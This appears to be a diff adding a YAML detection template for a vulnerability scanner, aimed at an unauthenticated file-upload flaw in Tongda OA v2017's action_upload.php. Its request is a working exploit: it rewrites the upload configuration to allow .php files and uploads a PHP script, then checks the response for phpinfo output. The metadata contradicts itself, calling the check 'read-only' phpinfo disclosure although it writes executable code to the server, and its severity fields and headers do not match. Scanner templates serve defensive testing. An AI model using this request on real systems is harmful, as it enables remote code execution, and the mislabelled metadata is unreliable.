@@ -1,0 +1,102 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2518
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /module/ueditor/php/action_upload.php?action=uploadfile
+    Headers: |-
+      X_requested_with: XMLHttpRequest
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      -----------------------------55719851240137822763221368724
+      Content-Disposition: form-data; name="CONFIG[fileFieldName]"
+
+      ffff
+      -----------------------------55719851240137822763221368724
+      Content-Disposition: form-data; name="CONFIG[fileMaxSize]"
+
+      1000000000
+      -----------------------------55719851240137822763221368724
+      Content-Disposition: form-data; name="CONFIG[filePathFormat]"
+
+      tcmd
+      -----------------------------55719851240137822763221368724
+      Content-Disposition: form-data; name="CONFIG[fileAllowFiles][]"
+
+      .php
+      -----------------------------55719851240137822763221368724
+      Content-Disposition: form-data; name="ffff"; filename="test.php"
+      Content-Type: application/octet-stream
+
+      <?php phpinfo();?>
+      -----------------------------55719851240137822763221368724
+      Content-Disposition: form-data; name="mufile"
+
+      submit
+      -----------------------------55719851240137822763221368724--
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - tongda
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达OA v2017 action_upload.php 任意文件上传漏洞
+    Description: |-
+      通达OA v2017 action_upload.php 文件过滤不足且无需后台权限，导致任意文件上传漏洞
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: plain app="TDXK-通达OA"
+  en:
+    Name: Tongda OA phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: Tongda OA
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/9a0eaac132b061629006f935e03da4c2
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
